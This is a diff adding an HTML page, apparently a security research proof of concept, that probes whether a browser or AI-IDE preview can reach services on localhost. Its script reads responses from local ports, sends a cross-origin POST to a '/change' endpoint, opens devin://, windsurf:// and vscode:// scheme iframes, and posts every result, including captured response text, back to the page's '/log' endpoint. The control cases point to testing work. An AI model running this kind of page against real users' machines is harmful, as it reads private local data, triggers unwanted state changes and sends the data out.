@@ -1,0 +1,45 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>i11066 LNA probe</title></head>
+<body><pre id="out">starting</pre>
+<script>
+(() => {
+  const runId = 'i11066-' + Date.now() + '-' + Math.random().toString(16).slice(2, 6);
+  const R = window.__I11066 = { runId, origin: location.origin, href: location.href, ua: navigator.userAgent, bridge: (typeof window.devinPreviewHost), isSecureContext: window.isSecureContext, results: [], t0: Date.now() };
+  const out = document.getElementById('out');
+  function show() { out.textContent = JSON.stringify(R, null, 1).slice(0, 12000); }
+  function rec(k, v) { R.results.push({ k, v, t: Date.now() - R.t0 }); show(); beacon({ k, v, runId, origin: location.origin }); }
+  function beacon(o) { try { fetch(location.origin + '/log', { method: 'POST', mode: 'no-cors', body: JSON.stringify(o) }); } catch (e) {} }
+  async function corsRead(k, url) {
+    try { const r = await fetch(url, { mode: 'cors', credentials: 'omit', cache: 'no-store' }); const t = await r.text();
+      rec(k, { ok: true, status: r.status, type: r.type, acao: r.headers.get('access-control-allow-origin'), body: t.slice(0, 160) });
+    } catch (e) { rec(k, { ok: false, err: String(e) }); }
+  }
+  async function noCors(k, url, opts) {
+    try { const r = await fetch(url, Object.assign({ mode: 'no-cors', cache: 'no-store' }, opts || {})); rec(k, { ok: true, status: r.status, type: r.type }); }
+    catch (e) { rec(k, { ok: false, err: String(e) }); }
+  }
+  async function run() {
+    rec('start', { runId, href: location.href, bridge: R.bridge, isSecureContext: R.isSecureContext });
+    await corsRead('cors_read_victim', 'http://127.0.0.1:8510/cors-read');
+    await noCors('nocors_victim', 'http://127.0.0.1:8510/nocors-read');
+    await noCors('post_change_victim', 'http://127.0.0.1:8510/change', { method: 'POST', body: 'who=i11066&run=' + runId });
+    await corsRead('strict_cors_control', 'http://127.0.0.1:8511/strict');
+    await noCors('ls_healthz_nocors', 'http://127.0.0.1:39395/healthz');
+    await noCors('closed_port_control', 'http://127.0.0.1:39999/');
+    await noCors('extserver_root_nocors', 'http://127.0.0.1:46183/');
+    await corsRead('ls_healthz_cors', 'http://127.0.0.1:39395/healthz');
+    try { const r = await fetch('http://127.0.0.1:8510/need-header', { mode: 'cors', credentials: 'omit', headers: { 'X-Probe': 'i11066' } }); const t = await r.text(); rec('preflight_header_read', { ok: true, status: r.status, body: t.slice(0, 120) }); }
+    catch (e) { rec('preflight_header_read', { ok: false, err: String(e) }); }
+    for (const scheme of ['devin', 'windsurf', 'vscode']) {
+      try {
+        const f = document.createElement('iframe'); f.style.cssText = 'width:200px;height:60px';
+        f.src = scheme + '://i11066probe'; document.body.appendChild(f);
+        rec('iframe_' + scheme, { ok: true, note: 'iframe appended ' + scheme + '://i11066probe' });
+      } catch (e) { rec('iframe_' + scheme, { ok: false, err: String(e) }); }
+      await new Promise(r => setTimeout(r, 500));
+    }
+    rec('done', { runId });
+  }
+  run();
+})();
+</script></body></html>
